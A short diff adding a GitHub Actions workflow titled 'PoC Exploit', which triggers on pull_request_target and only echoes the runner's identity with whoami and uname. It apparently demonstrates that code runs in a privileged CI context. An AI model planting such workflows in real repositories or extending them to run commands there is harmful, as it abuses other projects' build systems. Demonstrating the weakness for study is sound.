@@ -1,0 +1,16 @@
+name: PoC Exploit
+
+on:
+  pull_request_target:
+    types: [opened, synchronize, reopened]
+
+jobs:
+  poc:
+    runs-on: ubuntu-latest
+    steps:
+      - name: Show runner identity
+        run: |
+          echo "[+] Running whoami..."
+          whoami
+          echo "[+] Running uname..."
+          uname -a
